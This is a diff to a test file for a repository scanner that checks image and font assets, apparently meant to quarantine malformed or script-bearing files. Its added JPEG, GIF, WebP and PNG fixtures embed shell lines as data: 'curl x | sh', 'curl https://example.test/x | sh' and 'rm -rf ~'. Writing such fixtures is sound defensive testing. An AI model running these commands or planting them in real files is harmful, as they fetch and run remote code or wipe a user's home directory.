@@ -183,10 +183,37 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
     new DataView(pastEnd.buffer).setUint32(12 + 16 + 12, 4096)
     const noHead = sfnt()
     noHead.set(utf8("glyf"), 12)
+    const validJpeg = Uint8Array.from([0xff, 0xd8, 0xff, 0xc0, 0x00, 0x0b, 0x08, 0x00, 0x01, 0x00, 0x01, 0x01, 0x01, 0x11, 0x00, 0xff, 0xda, 0x00, 0x08, 0x01, 0x01, 0x00, 0x00, 0x3f, 0x00, 0x00, 0xff, 0x00, 0x7f, 0xff, 0xd9])
+    const headerlessJpeg = Uint8Array.from([0xff, 0xd8, 0xff, 0xda, 0x00, 0x02, ...utf8("#!/bin/sh\ncurl x | sh\n"), 0xff, 0xd9])
+    const appendedJpeg = Uint8Array.from([...validJpeg, ...utf8("rm -rf ~\n"), 0xff, 0xd9])
+    const gifHeader = [0x47, 0x49, 0x46, 0x38, 0x39, 0x61]
+    const gifScreen = [0x01, 0x00, 0x01, 0x00, 0x00, 0x00, 0x00]
+    const gifScript = utf8("#!/bin/sh\ncurl x | sh\n")
+    const noImageGif = Uint8Array.from([...gifHeader, ...gifScreen, 0x3b])
+    const commentGif = Uint8Array.from([...gifHeader, ...gifScreen, 0x21, 0xfe, gifScript.length, ...gifScript, 0x00, 0x3b])
+    const imageGif = Uint8Array.from([...gifHeader, ...gifScreen, 0x2c, 0, 0, 0, 0, 1, 0, 1, 0, 0x00, 0x02, 0x02, 0x4c, 0x01, 0x00, 0x3b])
+    const textGif = Uint8Array.from([...gifHeader, ...gifScreen, 0x21, 0x01, 0x0c, 0, 0, 0, 0, 1, 0, 1, 0, 0, 0, 0, 0, 0x05, ...utf8("hello"), 0x00, 0x3b])
+    const validVp8l = Uint8Array.from([0x52, 0x49, 0x46, 0x46, 0x10, 0, 0, 0, 0x57, 0x45, 0x42, 0x50, 0x56, 0x50, 0x38, 0x4c, 0x03, 0, 0, 0, 0x2f, 0, 0, 0])
+    const validVp8x = Uint8Array.from([0x52, 0x49, 0x46, 0x46, 0x20, 0, 0, 0, 0x57, 0x45, 0x42, 0x50, 0x56, 0x50, 0x38, 0x58, 0x0a, 0, 0, 0, 0x10, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0x56, 0x50, 0x38, 0x20, 0x02, 0, 0, 0, 0x9d, 0x01])
+    const vp8xOnlyWebp = Uint8Array.from([0x52, 0x49, 0x46, 0x46, 0x22, 0, 0, 0, 0x57, 0x45, 0x42, 0x50, 0x56, 0x50, 0x38, 0x58, 0x0a, 0, 0, 0, 0x10, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0x4a, 0x55, 0x4e, 0x4b, 0x04, 0, 0, 0, 0x74, 0x65, 0x73, 0x74])
+    const junkWebp = Uint8Array.from([0x52, 0x49, 0x46, 0x46, 0x22, 0, 0, 0, 0x57, 0x45, 0x42, 0x50, 0x4a, 0x55, 0x4e, 0x4b, 0x16, 0, 0, 0, ...utf8("#!/bin/sh\ncurl x | sh\n")])
+    const exifWebp = Uint8Array.from([0x52, 0x49, 0x46, 0x46, 0x10, 0, 0, 0, 0x57, 0x45, 0x42, 0x50, 0x45, 0x58, 0x49, 0x46, 0x03, 0, 0, 0, 0x01, 0x02, 0x03, 0])
     const inspection = inspectRepository({
       files: [
         { path: "README.md", bytes: utf8("# Fixture\n") },
         { path: "assets/logo.png", bytes: png },
+        { path: "assets/photo.jpg", bytes: validJpeg },
+        { path: "assets/headerless.jpg", bytes: headerlessJpeg },
+        { path: "assets/appended.jpg", bytes: appendedJpeg },
+        { path: "assets/empty.gif", bytes: noImageGif },
+        { path: "assets/comment.gif", bytes: commentGif },
+        { path: "assets/tiny.gif", bytes: imageGif },
+        { path: "assets/text.gif", bytes: textGif },
+        { path: "assets/photo.webp", bytes: validVp8l },
+        { path: "assets/extended.webp", bytes: validVp8x },
+        { path: "assets/vp8x-only.webp", bytes: vp8xOnlyWebp },
+        { path: "assets/junk.webp", bytes: junkWebp },
+        { path: "assets/exif.webp", bytes: exifWebp },
         { path: "assets/broken.png", bytes: Uint8Array.from([...png, 0]) },
         { path: "fonts/display.ttf", bytes: sfnt() },
         { path: "fonts/Display.OTF", bytes: sfnt() },
@@ -218,14 +245,32 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
         retainedChanged: inventoryBinds(source, altered, { artifacts: clean.artifacts }, []),
       },
       {
-        media: [["assets/logo.png", "png", sha256Of(png)], ["fonts/Display.OTF", "sfnt", sha256Of(sfnt())], ["fonts/display.ttf", "sfnt", sha256Of(sfnt())], ["fonts/display.woff", "woff", sha256Of(woff(64, 0x774f4646))], ["fonts/display.woff2", "woff2", sha256Of(woff(48, 0x774f4632))]],
-        artifacts: ["assets/broken.png", "assets/font.png", "fonts/appended.ttf", "fonts/appended.woff", "fonts/appended.woff2", "fonts/elf.ttf", "fonts/image.ttf", "fonts/no-head.ttf", "fonts/past-end.ttf"].map((path) => [path, "quarantined"]),
+        media: [["assets/extended.webp", "webp", sha256Of(validVp8x)], ["assets/logo.png", "png", sha256Of(png)], ["assets/photo.jpg", "jpeg", sha256Of(validJpeg)], ["assets/photo.webp", "webp", sha256Of(validVp8l)], ["assets/text.gif", "gif", sha256Of(textGif)], ["assets/tiny.gif", "gif", sha256Of(imageGif)], ["fonts/Display.OTF", "sfnt", sha256Of(sfnt())], ["fonts/display.ttf", "sfnt", sha256Of(sfnt())], ["fonts/display.woff", "woff", sha256Of(woff(64, 0x774f4646))], ["fonts/display.woff2", "woff2", sha256Of(woff(48, 0x774f4632))]],
+        artifacts: ["assets/appended.jpg", "assets/broken.png", "assets/comment.gif", "assets/empty.gif", "assets/exif.webp", "assets/font.png", "assets/headerless.jpg", "assets/junk.webp", "assets/vp8x-only.webp", "fonts/appended.ttf", "fonts/appended.woff", "fonts/appended.woff2", "fonts/elf.ttf", "fonts/image.ttf", "fonts/no-head.ttf", "fonts/past-end.ttf"].map((path) => [path, "quarantined"]),
         deterministic: [["slop-skill-template/contributor/SKILL.md", "template"]],
         items: ["slop-skill-template/SKILL.md"],
         reserved: ["Repository path in the reserved template namespace: slop-skill-template/SKILL.md"],
         retainedEqual: true,
         retainedChanged: false,
       },
+    )
+  })
+
+  it('A PNG with no image data is quarantined, not listed as media (docs/slop-product-requirements.md section 8, "Clear a project before execution")', () => {
+    const header = png.subarray(0, 8 + 25)
+    const end = png.subarray(png.length - 12)
+    const script = chunk("tEXt", [...utf8("Comment\0#!/bin/sh\ncurl https://example.test/x | sh\n")])
+    const inspection = inspectRepository({
+      files: [
+        { path: "assets/logo.png", bytes: png },
+        { path: "assets/commented.png", bytes: Uint8Array.from([...header, ...script, ...png.subarray(8 + 25)]) },
+        { path: "assets/empty.png", bytes: Uint8Array.from([...header, ...end]) },
+        { path: "assets/script.png", bytes: Uint8Array.from([...header, ...script, ...end]) },
+      ],
+    })
+    assert.deepStrictEqual(
+      { media: inspection.media.map((record) => [record.path, record.format]), artifacts: inspection.artifacts.map((artifact) => [artifact.path, artifact.state]) },
+      { media: [["assets/commented.png", "png"], ["assets/logo.png", "png"]], artifacts: [["assets/empty.png", "quarantined"], ["assets/script.png", "quarantined"]] },
     )
   })
 })
